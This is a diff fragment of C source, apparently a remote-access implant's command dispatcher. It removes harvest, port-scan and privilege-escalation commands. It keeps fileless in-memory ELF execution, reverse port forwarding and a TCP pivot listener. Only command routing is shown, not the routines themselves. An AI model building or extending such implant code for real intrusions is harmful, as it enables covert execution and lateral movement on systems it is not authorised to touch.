@@ -428,10 +428,6 @@ static void dispatch_job(uint32_t cmd, uint32_t req_id, Parser* p) {
         break;
     }
 
-    case TENGU_HARVEST:
-        cmd_harvest(req_id);
-        break;
-
     case TENGU_MEMFD: {
         size_t   elf_len  = 0;
         uint8_t* elf_data = parser_bytes(p, &elf_len);
@@ -440,17 +436,6 @@ static void dispatch_job(uint32_t cmd, uint32_t req_id, Parser* p) {
             cmd_memfd(req_id, elf_data, elf_len, args ? args : "");
         free(elf_data);
         free(args);
-        break;
-    }
-
-    case TENGU_PORTSCAN: {
-        char* target   = parser_str(p);
-        char* ports    = parser_str(p);
-        int   timeout  = (int)parser_u32le(p);
-        if (target && ports)
-            cmd_portscan(req_id, target, ports, timeout);
-        free(target);
-        free(ports);
         break;
     }
 
@@ -483,10 +468,6 @@ static void dispatch_job(uint32_t cmd, uint32_t req_id, Parser* p) {
         rportfwd_close(conn_id);
         break;
     }
-
-    case TENGU_PRIVESC:
-        cmd_privesc(req_id);
-        break;
 
     case TENGU_PIVOT_TCP_LISTEN: {
         uint32_t port = parser_u32le(p);
